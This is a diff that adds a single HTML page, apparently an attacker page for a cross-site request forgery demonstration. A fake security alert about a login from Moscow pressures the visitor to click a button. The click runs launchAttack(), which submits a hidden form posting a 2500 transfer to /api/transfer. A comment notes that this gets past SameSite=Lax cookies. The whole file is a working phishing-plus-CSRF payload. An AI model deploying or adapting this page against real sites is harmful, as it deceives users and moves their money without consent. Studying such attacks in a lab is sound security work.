@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <title>Critical Security Alert - Support</title>
+    <style>
+        body {
+            font-family: Segoe UI, sans-serif;
+            background: #f4f4f4;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .box {
+            background: white;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            max-width: 500px;
+            text-align: center;
+        }
+
+        .icon {
+            font-size: 48px;
+            color: #e74c3c;
+            margin-bottom: 20px;
+        }
+
+        .btn {
+            display: inline-block;
+            background: #3498db;
+            color: white;
+            padding: 12px 25px;
+            border-radius: 5px;
+            text-decoration: none;
+            font-weight: bold;
+            margin-top: 20px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="box">
+        <div class="icon">⚠️</div>
+        <h1>Unauthorized Access Detected</h1>
+        <p>Your account was recently accessed from <strong>Moscow, RU</strong>.</p>
+        <p>To avoid a permanent block, click below to verify and sync your identity.</p>
+        <div class="btn" onclick="launchAttack()">Secure My Account Now</div>
+    </div>
+
+    <!-- The "Invisible" CSRF Form -->
+    <form id="csrf_form" method="POST" action="/api/transfer">
+        <input type="hidden" name="amount" value="2500">
+        <input type="hidden" name="to" value="SECURITY_RECOVERY_NODE">
+    </form>
+
+    <script>
+        function launchAttack() {
+            // Top-level submission is required for SameSite=Lax cookies to work across ports
+            document.getElementById('csrf_form').submit();
+        }
+    </script>
+</body>
+
+</html>
